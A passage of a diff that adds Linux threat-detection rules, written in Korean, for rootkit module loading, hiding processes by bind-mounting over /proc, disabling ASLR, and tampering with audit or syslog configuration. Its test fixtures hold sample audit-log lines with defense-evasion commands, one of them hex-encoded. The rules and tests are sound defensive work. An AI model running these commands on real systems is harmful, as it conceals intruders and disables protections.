+        type=EXECVE msg=audit(1764706966.138:8138): argc=2 a0="touch" a1="/etc/nginx/conf.d/new.conf"
+        type=CWD msg=audit(1764706966.138:8138): cwd="/root"
+        type=PATH msg=audit(1764706966.138:8138): item=0 name="/usr/bin/touch" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706966.138:8138):
+- key: lnx-insmod-unusual-path
+  title: 표준 위치가 아닌 커널 모듈 로드
+  description: insmod/modprobe 로 /lib/modules 가 아닌 곳(/tmp, 홈 폴더 등)의 .ko 파일을 커널에 올렸다. 프로세스·파일을 숨기는 커널 루트킷 설치 단계일 수 있다.
+  level: high
+  tags: [attack.defense_evasion, attack.persistence, attack.t1547.006, attack.t1014]
+  falsepositives: [직접 빌드한 드라이버 시험]
+  detection:
+    sel: {CommandLine|re: '^(?:\S*/)?(?:insmod|modprobe)(?=\s|$).*\.ko(?:\.xz|\.zst|\.gz)?(?:\s|$)'}
+    filter:
+      CommandLine|contains: [/lib/modules/, /usr/lib/modules/]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706973.139:8139): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8139 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="kmod" exe="/usr/bin/kmod" key="exec"
+        type=EXECVE msg=audit(1764706973.139:8139): argc=2 a0="insmod" a1="/tmp/.k/diamorphine.ko"
+        type=CWD msg=audit(1764706973.139:8139): cwd="/root"
+        type=PATH msg=audit(1764706973.139:8139): item=0 name="/usr/bin/kmod" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706973.139:8139):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/sbin/insmod /dev/shm/rk.ko'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706980.140:8140): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8140 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="kmod" exe="/usr/bin/kmod" key="exec"
+        type=EXECVE msg=audit(1764706980.140:8140): argc=2 a0="insmod" a1="/lib/modules/5.15.0-91-generic/kernel/drivers/net/dummy.ko"
+        type=CWD msg=audit(1764706980.140:8140): cwd="/root"
+        type=PATH msg=audit(1764706980.140:8140): item=0 name="/usr/bin/kmod" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706980.140:8140):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706987.141:8141): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8141 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="kmod" exe="/usr/bin/kmod" key="exec"
+        type=EXECVE msg=audit(1764706987.141:8141): argc=2 a0="modprobe" a1="br_netfilter"
+        type=CWD msg=audit(1764706987.141:8141): cwd="/root"
+        type=PATH msg=audit(1764706987.141:8141): item=0 name="/usr/bin/kmod" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706987.141:8141):
+- key: lnx-bind-mount-over-proc
+  title: 프로세스 정보(/proc) 위에 다른 폴더를 덮어 씌움
+  description: mount --bind 로 /proc/<번호> 위에 다른 폴더를 덮어 특정 프로세스가 ps·top 에 안 보이게 했다. 채굴기·백도어 숨기기 수법이다.
+  level: high
+  tags: [attack.defense_evasion, attack.t1564]
+  detection:
+    sel:
+      Image|endswith: /mount
+      CommandLine|contains: [--bind, -o bind, '-B ']
+    sel_p: {CommandLine|re: \s/proc/\d+}
+    condition: sel and sel_p
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706994.142:8142): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8142 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="mount" exe="/usr/bin/mount" key="exec"
+        type=EXECVE msg=audit(1764706994.142:8142): argc=4 a0="mount" a1="--bind" a2="/tmp/empty" a3="/proc/31337"
+        type=CWD msg=audit(1764706994.142:8142): cwd="/root"
+        type=PATH msg=audit(1764706994.142:8142): item=0 name="/usr/bin/mount" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706994.142:8142):
+    - audit: |-
+        type=SYSCALL msg=audit(1764707001.143:8143): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8143 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="mount" exe="/usr/bin/mount" key="exec"
+        type=EXECVE msg=audit(1764707001.143:8143): argc=5 a0="mount" a1="-o" a2="bind" a3="/var/tmp/.d" a4="/proc/4242"
+        type=CWD msg=audit(1764707001.143:8143): cwd="/root"
+        type=PATH msg=audit(1764707001.143:8143): item=0 name="/usr/bin/mount" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764707001.143:8143):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764707008.144:8144): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8144 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="mount" exe="/usr/bin/mount" key="exec"
+        type=EXECVE msg=audit(1764707008.144:8144): argc=4 a0="mount" a1="--bind" a2="/srv/data" a3="/mnt/data"
+        type=CWD msg=audit(1764707008.144:8144): cwd="/root"
+        type=PATH msg=audit(1764707008.144:8144): item=0 name="/usr/bin/mount" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764707008.144:8144):
+- key: lnx-sysctl-disable-aslr
+  title: 메모리 보호(ASLR) 끄기
+  description: sysctl 로 kernel.randomize_va_space 를 0 으로 바꿔 주소 무작위화를 껐다. 메모리 공격(익스플로잇)을 쉽게 만들려는 행동이다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1562.001]
+  detection:
+    sel: {CommandLine|re: randomize_va_space\s*=\s*0|0\s*>\s*/proc/sys/kernel/randomize_va_space}
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764707015.145:8145): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8145 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="sysctl" exe="/usr/sbin/sysctl" key="exec"
+        type=EXECVE msg=audit(1764707015.145:8145): argc=3 a0="sysctl" a1="-w" a2="kernel.randomize_va_space=0"
+        type=CWD msg=audit(1764707015.145:8145): cwd="/root"
+        type=PATH msg=audit(1764707015.145:8145): item=0 name="/usr/sbin/sysctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764707015.145:8145):
+    - audit: |-
+        type=SYSCALL msg=audit(1764707022.146:8146): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8146 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764707022.146:8146): argc=3 a0="sh" a1="-c" a2=6563686F2030203E202F70726F632F7379732F6B65726E656C2F72616E646F6D697A655F76615F7370616365
+        type=CWD msg=audit(1764707022.146:8146): cwd="/root"
+        type=PATH msg=audit(1764707022.146:8146): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764707022.146:8146):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764707029.147:8147): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8147 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="sysctl" exe="/usr/sbin/sysctl" key="exec"
+        type=EXECVE msg=audit(1764707029.147:8147): argc=3 a0="sysctl" a1="-w" a2="vm.swappiness=10"
+        type=CWD msg=audit(1764707029.147:8147): cwd="/root"
+        type=PATH msg=audit(1764707029.147:8147): item=0 name="/usr/sbin/sysctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764707029.147:8147):
+    - audit: |-
+        type=SYSCALL msg=audit(1764707036.148:8148): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8148 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="sysctl" exe="/usr/sbin/sysctl" key="exec"
+        type=EXECVE msg=audit(1764707036.148:8148): argc=2 a0="sysctl" a1="kernel.randomize_va_space"
+        type=CWD msg=audit(1764707036.148:8148): cwd="/root"
+        type=PATH msg=audit(1764707036.148:8148): item=0 name="/usr/sbin/sysctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764707036.148:8148):
+- key: lnx-audit-rules-dir-write
+  title: 감사 규칙 설정 폴더(/etc/audit/rules.d) 수정
+  description: auditd 규칙 파일을 패키지 관리자·편집기가 아닌 프로그램이 고쳤다. 감시 규칙을 지우거나 약하게 만들어 다음 재시작 후 기록을 피하려는 것일 수 있다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1562.012]
+  logsource: {product: linux, category: file_event}
+  falsepositives: [구성 관리 도구(Ansible 등)의 배포]
+  detection:
+    sel:
+    - {TargetFilename|startswith: /etc/audit/rules.d/}
+    - {TargetFilename: /etc/audit/auditd.conf}
+    filter:
+      Image|endswith: [/dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd, /microdnf, /pacman, /vim, /vi, /vim.basic, /vim.tiny, /nvim, /nano,
+        /emacs, /mcedit, /sudo]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764707043.149:8149): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8149 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764707043.149:8149): cwd="/root"
+        type=PATH msg=audit(1764707043.149:8149): item=0 name="/etc/audit/rules.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764707043.149:8149): item=1 name="/etc/audit/rules.d/audit.rules" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764707043.149:8149):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764707050.150:8150): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8150 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="vim.basic" exe="/usr/bin/vim.basic" key="watch"
+        type=CWD msg=audit(1764707050.150:8150): cwd="/root"
+        type=PATH msg=audit(1764707050.150:8150): item=0 name="/etc/audit/rules.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764707050.150:8150): item=1 name="/etc/audit/rules.d/audit.rules" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764707050.150:8150):
+- key: lnx-syslog-config-write
+  title: 시스템 로그 설정(rsyslog/journald) 수정
+  description: rsyslog·journald 설정을 패키지 관리자·편집기가 아닌 프로그램이 썼다. 특정 로그를 버리거나 저장을 끄게 바꿔 흔적을 숨기려는 것일 수 있다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1562.006]
+  logsource: {product: linux, category: file_event}
+  falsepositives: [구성 관리 도구의 배포]
+  detection:
+    sel:
+    - TargetFilename|startswith: [/etc/rsyslog.d/, /etc/systemd/journald.conf.d/, /etc/syslog-ng/]
+    - TargetFilename: [/etc/rsyslog.conf, /etc/systemd/journald.conf, /etc/syslog.conf]
+    filter:
+      Image|endswith: [/dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd, /microdnf, /pacman, /vim, /vi, /vim.basic, /vim.tiny, /nvim, /nano,
+        /emacs, /mcedit, /sudo]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764707057.151:8151): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8151 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764707057.151:8151): cwd="/root"
+        type=PATH msg=audit(1764707057.151:8151): item=0 name="/etc/rsyslog.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764707057.151:8151): item=1 name="/etc/rsyslog.d/00-drop.conf" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764707057.151:8151):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764707064.152:8152): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8152 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dpkg" exe="/usr/bin/dpkg" key="watch"
+        type=CWD msg=audit(1764707064.152:8152): cwd="/root"
+        type=PATH msg=audit(1764707064.152:8152): item=0 name="/etc/rsyslog.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764707064.152:8152): item=1 name="/etc/rsyslog.d/50-default.conf" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764707064.152:8152):
